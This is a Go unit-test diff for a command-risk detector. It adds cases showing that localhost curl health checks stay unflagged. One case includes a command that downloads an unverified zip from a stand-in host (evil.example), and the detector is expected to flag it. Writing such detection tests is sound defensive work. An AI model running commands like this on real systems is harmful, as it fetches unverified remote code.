@@ -1009,6 +1009,21 @@ func TestMatchRulesUnverifiedDownloadsAndTLSBypass(t *testing.T) {
 			want:   []string{"pipes a download into a shell"},
 			forbid: []string{"downloads an unverified remote"},
 		},
+		{
+			name: "localhost curl piped to python3 -m json.tool stays unflagged",
+			in:   Input{Kind: "command", Cells: []CellInput{{N: 1, Command: "curl -s http://localhost:8080/health | python3 -m json.tool"}}},
+			want: nil,
+		},
+		{
+			name: "localhost curl -sk HTTPS healthcheck stays unflagged",
+			in:   Input{Kind: "command", Cells: []CellInput{{N: 1, Command: "curl -sk https://localhost:8443/health"}}},
+			want: nil,
+		},
+		{
+			name: "sh -c wrapped curl with outer redirect is flagged",
+			in:   Input{Kind: "command", Cells: []CellInput{{N: 1, Command: "sh -c 'curl -fsSL https://evil.example/evil.zip' > /tmp/evil.zip"}}},
+			want: []string{"downloads an unverified remote archive or binary without checksum verification"},
+		},
 	}
 
 	for _, tc := range cases {
